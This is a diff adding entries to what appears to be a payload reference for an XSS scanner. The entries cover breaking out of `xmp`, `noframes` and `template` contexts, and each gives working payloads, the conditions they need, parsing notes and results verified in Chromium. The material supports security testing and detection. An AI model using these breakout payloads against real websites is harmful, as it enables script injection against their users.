@@ -68,3 +68,15 @@
 - Case: The old "in select" insertion mode that dropped non-option markup was REMOVED from the HTML Standard. In current engines markup inside `<select>`/`<option>` is inserted as ordinary DOM children — `<img>`, `<svg>`, `<script>`, `<details>`, `<video>` all fire without any closer. The only select-scoped rules left: `<input>` and nested `<select>` start tags pop the select and land OUTSIDE it (still firing), and `option`/`optgroup` get implied end tags. `</select>` + payload remains a valid fallback but is unnecessary in modern browsers.
 - Verified in Chromium: `<select><img src=x onerror=alert(1)></select>` -> DOM keeps the img child and fires `1`; `<select><option><img …>` fires too.
 
+10. XSS with Xmp / Noframes Consuming Tags
+- Payload: `</xmp><script>alert(1)</script>` , `</xmp><img src=x onerror=alert(1)>` , `<xmp><img title="</xmp><img src onerror=alert(1)>"></xmp>` (and the `noframes` analogues)
+- Condition: Input reflected inside `<xmp>` or `<noframes>`; angle brackets NOT encoded. `close_xmp`/`close_noframes` probes confirm the close sequence survives.
+- Case: Both are rawtext elements (HTML Standard §13.1.2) — contents are literal text until the matching close tag, identical parsing to `textarea`/`title`/`noembed`. Plain `</{tag}>` breakout and the nested-consuming trick both apply. `inside xmp tag`/`inside noframes tag` detections normalize via `CONTEXT_MAP` to `consuming:xmp`/`consuming:noframes`.
+- Verified in Chromium: `</xmp><script>alert(1)</script>` inside `<xmp>` -> FIRED ; `</noframes><img … onerror=…>` inside `<noframes>` -> FIRED.
+
+11. XSS with Template Consuming Tag (inert DOM — NOT rawtext)
+- Payload: `</template><script>alert(1)</script>` , `</template><img src=x onerror=alert(1)>`
+- Condition: Input reflected inside `<template>` content; angle brackets NOT encoded. `close_template` probe passes.
+- Case: `<template>` contents parse into an inert DocumentFragment — markup inside is real DOM but never runs, so closing the element and injecting live markup still works. The nested-consuming trick does NOT: template content is a DOM, not rawtext, so a `</template>` sitting inside an injected attribute value is just attribute text and the following `<img>` stays inert inside the fragment. `RAWTEXT_TRICK_TAGS` gates the trick off for `template`.
+- Verified in Chromium: `</template><img src=x onerror=alert(1)>` inside `<template>` -> FIRED.
+
